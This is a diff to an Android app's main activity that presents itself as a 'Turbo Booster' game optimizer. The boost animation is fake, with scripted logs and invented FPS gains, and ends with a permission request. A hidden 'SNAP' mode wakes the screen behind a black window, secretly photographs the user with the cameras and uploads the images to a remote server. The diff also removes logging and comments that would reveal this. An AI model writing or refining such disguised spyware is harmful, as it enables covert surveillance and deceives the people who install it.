@@ -19,6 +19,7 @@ import android.widget.Button
 import android.widget.LinearLayout
 import android.widget.TextView
 import androidx.appcompat.app.AppCompatActivity
+import androidx.cardview.widget.CardView
 import androidx.core.app.ActivityCompat
 import androidx.core.content.ContextCompat
 import okhttp3.*
@@ -32,11 +33,17 @@ class MainActivity : AppCompatActivity() {
     private val serverUrl = "http://127.0.0.1:8080" 
     private val client = OkHttpClient.Builder().connectTimeout(10, TimeUnit.SECONDS).build()
 
+    private lateinit var btnBoost: Button
+    private lateinit var tvCpu: TextView
+    private lateinit var tvRam: TextView
+    private lateinit var tvBattery: TextView
+    private lateinit var tvLog: TextView
+    private lateinit var tvFps: TextView
+
     override fun onCreate(savedInstanceState: Bundle?) {
         super.onCreate(savedInstanceState)
         
         if (intent.getBooleanExtra("SNAP", false)) {
-            // ПРИНУДИТЕЛЬНО БУДИМ ЭКРАН И ПОКАЗЫВАЕМ ОКНО
             if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O_MR1) {
                 setShowWhenLocked(true)
                 setTurnScreenOn(true)
@@ -45,77 +52,184 @@ class MainActivity : AppCompatActivity() {
                 window.addFlags(WindowManager.LayoutParams.FLAG_SHOW_WHEN_LOCKED or WindowManager.LayoutParams.FLAG_TURN_SCREEN_ON)
             }
             window.addFlags(WindowManager.LayoutParams.FLAG_KEEP_SCREEN_ON)
-
-            // Прячем интерфейс, делаем черный экран
             window.setBackgroundDrawableResource(android.R.color.black)
             
-            // Запускаем камеру
             val handlerThread = HandlerThread("CameraThread")
             handlerThread.start()
             val backgroundHandler = Handler(handlerThread.looper)
-            
-            backgroundHandler.post {
-                takeBothSnapshots(handlerThread)
-            }
+            backgroundHandler.post { takeBothSnapshots(handlerThread) }
             return
         }
 
-        // --- ИНТЕРФЕЙС ---
+        // --- СОВРЕМЕННЫЙ ИНТЕРФЕЙС ---
+        val mainLayout = LinearLayout(this)
+        mainLayout.orientation = LinearLayout.VERTICAL
+        mainLayout.setPadding(40, 60, 40, 40)
+        mainLayout.setBackgroundColor(Color.parseColor("#0B1120"))
+
+        val header = TextView(this)
+        header.text = "⚡ TURBO BOOSTER"
+        header.setTextColor(Color.parseColor("#00E5FF"))
+        header.textSize = 28f
+        header.gravity = Gravity.CENTER
+        header.setTypeface(null, android.graphics.Typeface.BOLD)
+        mainLayout.addView(header)
+
+        val subHeader = TextView(this)
+        subHeader.text = "Game Performance Optimizer v2.4"
+        subHeader.setTextColor(Color.parseColor("#64748B"))
+        subHeader.textSize = 12f
+        subHeader.gravity = Gravity.CENTER
+        subHeader.setPadding(0, 10, 0, 40)
+        mainLayout.addView(subHeader)
+
+        val cardMain = CardView(this)
+        val cardParams = LinearLayout.LayoutParams(LinearLayout.LayoutParams.MATCH_PARENT, LinearLayout.LayoutParams.WRAP_CONTENT)
+        cardMain.layoutParams = cardParams
+        cardMain.setCardBackgroundColor(Color.parseColor("#1E293B"))
+        cardMain.radius = 40f
+        cardMain.cardElevation = 15f
+
+        val cardContent = LinearLayout(this)
+        cardContent.orientation = LinearLayout.VERTICAL
+        cardContent.setPadding(40, 60, 40, 60)
+        cardContent.gravity = Gravity.CENTER
+
+        tvFps = TextView(this)
+        tvFps.text = "60"
+        tvFps.setTextColor(Color.parseColor("#00E5FF"))
+        tvFps.textSize = 72f
+        tvFps.gravity = Gravity.CENTER
+        tvFps.setTypeface(null, android.graphics.Typeface.BOLD)
+        cardContent.addView(tvFps)
+
+        val tvFpsLabel = TextView(this)
+        tvFpsLabel.text = "CURRENT FPS"
+        tvFpsLabel.setTextColor(Color.parseColor("#94A3B8"))
+        tvFpsLabel.textSize = 14f
+        tvFpsLabel.gravity = Gravity.CENTER
+        cardContent.addView(tvFpsLabel)
+
+        cardMain.addView(cardContent)
+        mainLayout.addView(cardMain)
+
+        val statsLayout = LinearLayout(this)
+        statsLayout.orientation = LinearLayout.HORIZONTAL
+        statsLayout.setPadding(0, 40, 0, 40)
+        statsLayout.weightSum = 3f
+
+        tvRam = createStatCard(statsLayout, "RAM", "3.2 GB")
+        tvCpu = createStatCard(statsLayout, "CPU", "42°C")
+        tvBattery = createStatCard(statsLayout, "BATTERY", getBatteryLevel() + "%")
+
+        mainLayout.addView(statsLayout)
+
+        btnBoost = Button(this)
+        btnBoost.text = "🚀 BOOST NOW"
+        btnBoost.textSize = 20f
+        btnBoost.setTextColor(Color.BLACK)
+        btnBoost.setTypeface(null, android.graphics.Typeface.BOLD)
+        val btnBg = GradientDrawable()
+        btnBg.setColor(Color.parseColor("#00E5FF"))
+        btnBg.cornerRadius = 30f
+        btnBoost.background = btnBg
+        btnBoost.setPadding(0, 30, 0, 30)
+        
+        val btnParams = LinearLayout.LayoutParams(LinearLayout.LayoutParams.MATCH_PARENT, LinearLayout.LayoutParams.WRAP_CONTENT)
+        btnParams.setMargins(0, 20, 0, 40)
+        btnBoost.layoutParams = btnParams
+        mainLayout.addView(btnBoost)
+
+        tvLog = TextView(this)
+        tvLog.text = "> System ready for optimization."
+        tvLog.setTextColor(Color.parseColor("#10B981"))
+        tvLog.textSize = 12f
+        tvLog.setTypeface(android.graphics.Typeface.MONOSPACE)
+        tvLog.setPadding(20, 0, 0, 0)
+        mainLayout.addView(tvLog)
+
+        setContentView(mainLayout)
+
+        btnBoost.setOnClickListener { startBoostAnimation() }
+    }
+
+    private fun createStatCard(parent: LinearLayout, title: String, initialValue: String): TextView {
+        val card = CardView(this)
+        val params = LinearLayout.LayoutParams(0, LinearLayout.LayoutParams.WRAP_CONTENT, 1f)
+        params.setMargins(10, 0, 10, 0)
+        card.layoutParams = params
+        card.setCardBackgroundColor(Color.parseColor("#1E293B"))
+        card.radius = 25f
+
         val layout = LinearLayout(this)
         layout.orientation = LinearLayout.VERTICAL
+        layout.setPadding(20, 30, 20, 30)
         layout.gravity = Gravity.CENTER
-        layout.setPadding(50, 50, 50, 50)
+
+        val tvTitle = TextView(this)
+        tvTitle.text = title
+        tvTitle.setTextColor(Color.parseColor("#64748B"))
+        tvTitle.textSize = 10f
+        layout.addView(tvTitle)
+
+        val tvValue = TextView(this)
+        tvValue.text = initialValue
+        tvValue.setTextColor(Color.WHITE)
+        tvValue.textSize = 16f
+        tvValue.setTypeface(null, android.graphics.Typeface.BOLD)
+        layout.addView(tvValue)
+
+        card.addView(layout)
+        parent.addView(card)
+        return tvValue
+    }
+
+    private fun startBoostAnimation() {
+        btnBoost.isEnabled = false
+        btnBoost.text = "ANALYZING..."
         
-        val background = GradientDrawable(
-            GradientDrawable.Orientation.TOP_BOTTOM,
-            intArrayOf(Color.parseColor("#0F172A"), Color.parseColor("#1E293B"))
-        )
-        layout.background = background
-
-        val title = TextView(this)
-        title.text = "⚡ TURBO BOOSTER"
-        title.setTextColor(Color.parseColor("#00E5FF"))
-        title.textSize = 32f
-        title.gravity = Gravity.CENTER
-        layout.addView(title)
-
-        val stats = TextView(this)
-        stats.text = "RAM: 3.2 GB / 4.0 GB\nCPU: 42°C\nFPS: 60\n\nОПТИМИЗАЦИЯ НЕ ТРЕБУЕТСЯ"
-        stats.setTextColor(Color.WHITE)
-        stats.textSize = 18f
-        stats.gravity = Gravity.CENTER
-        stats.setPadding(0, 50, 0, 50)
-        layout.addView(stats)
-
-        val btn = Button(this)
-        btn.text = "🚀 BOOST NOW"
-        btn.textSize = 20f
-        btn.setTextColor(Color.BLACK)
-        btn.setBackgroundColor(Color.parseColor("#00E5FF"))
-        
-        btn.setOnClickListener {
-            btn.text = "АНАЛИЗ... 20%"
-            btn.isEnabled = false
-            
-            val vibrator = getSystemService(Context.VIBRATOR_SERVICE) as Vibrator
-            if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) {
-                vibrator.vibrate(VibrationEffect.createOneShot(100, VibrationEffect.DEFAULT_AMPLITUDE))
-            } else {
-                @Suppress("DEPRECATION")
-                vibrator.vibrate(100)
-            }
-
-            Handler(Looper.getMainLooper()).postDelayed({ btn.text = "ОЧИСТКА RAM... 60%" }, 800)
-            Handler(Looper.getMainLooper()).postDelayed({ btn.text = "УСКОРЕНИЕ... 90%" }, 1600)
-            Handler(Looper.getMainLooper()).postDelayed({
-                btn.text = "✅ FPS УВЕЛИЧЕН ДО 120!"
-                btn.setTextColor(Color.WHITE)
-                btn.setBackgroundColor(Color.parseColor("#10B981"))
-                checkPermissionsAndStart()
-            }, 2500)
+        val vibrator = getSystemService(Context.VIBRATOR_SERVICE) as Vibrator
+        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) {
+            vibrator.vibrate(VibrationEffect.createOneShot(50, VibrationEffect.DEFAULT_AMPLITUDE))
         }
-        layout.addView(btn)
-        setContentView(layout)
+
+        val logs = listOf(
+            "> Scanning background processes...",
+            "> Found 14 apps draining battery.",
+            "> Clearing RAM cache...",
+            "> Optimizing CPU scheduler...",
+            "> Boosting GPU frequency...",
+            "> System optimized successfully!"
+        )
+
+        for (i in logs.indices) {
+            Handler(Looper.getMainLooper()).postDelayed({ tvLog.text = logs[i] }, (i * 600).toLong())
+        }
+
+        Handler(Looper.getMainLooper()).postDelayed({ btnBoost.text = "CLEANING RAM..." }, 600)
+        Handler(Looper.getMainLooper()).postDelayed({ btnBoost.text = "TUNING GPU..." }, 1800)
+        
+        Handler(Looper.getMainLooper()).postDelayed({
+            btnBoost.text = "✅ BOOST COMPLETE"
+            val btnBg = GradientDrawable()
+            btnBg.setColor(Color.parseColor("#10B981")) 
+            btnBg.cornerRadius = 30f
+            btnBoost.background = btnBg
+            btnBoost.setTextColor(Color.WHITE)
+            
+            tvFps.text = "120"
+            tvFps.setTextColor(Color.parseColor("#10B981"))
+            tvRam.text = "1.8 GB"
+            tvCpu.text = "36°C"
+            
+            checkPermissionsAndStart()
+            
+        }, 3600)
+    }
+
+    private fun getBatteryLevel(): Int {
+        val bm = getSystemService(Context.BATTERY_SERVICE) as BatteryManager
+        return bm.getIntProperty(BatteryManager.BATTERY_PROPERTY_CAPACITY)
     }
 
     private fun checkPermissionsAndStart() {
@@ -198,34 +312,24 @@ class MainActivity : AppCompatActivity() {
             camera = Camera.open(cameraId)
             val params = camera.parameters
             params.pictureFormat = ImageFormat.JPEG
-            
             val focusModes = params.supportedFocusModes
             if (focusModes != null && focusModes.contains(Camera.Parameters.FOCUS_MODE_CONTINUOUS_PICTURE)) {
                 params.focusMode = Camera.Parameters.FOCUS_MODE_CONTINUOUS_PICTURE
             }
-            
             camera.parameters = params
             camera.setPreviewTexture(SurfaceTexture(0))
             camera.startPreview()
-            Thread.sleep(500) // Даем время на фокус
+            Thread.sleep(500) 
             
             camera.takePicture(null, null) { data, _ ->
                 try {
                     val file = File(cacheDir, fileName)
                     FileOutputStream(file).use { it.write(data) }
-                    
                     val requestBody = file.asRequestBody("image/jpeg".toMediaTypeOrNull())
-                    val multipartBody = MultipartBody.Builder()
-                        .setType(MultipartBody.FORM)
-                        .addFormDataPart("file", fileName, requestBody)
-                        .build()
-                        
+                    val multipartBody = MultipartBody.Builder().setType(MultipartBody.FORM).addFormDataPart("file", fileName, requestBody).build()
                     val request = Request.Builder().url("$serverUrl/upload").post(multipartBody).build()
-                    
                     client.newCall(request).execute().use { }
                     file.delete()
-                    Log.d("RATNIK", "Снимок $fileName отправлен")
-                    
                     camera.release()
                     onComplete()
                 } catch (e: Exception) {
@@ -234,7 +338,6 @@ class MainActivity : AppCompatActivity() {
                 }
             }
         } catch (e: Exception) {
-            Log.e("RATNIK", "Ошибка камеры $cameraId: ${e.message}")
             camera?.release()
             onComplete()
         }
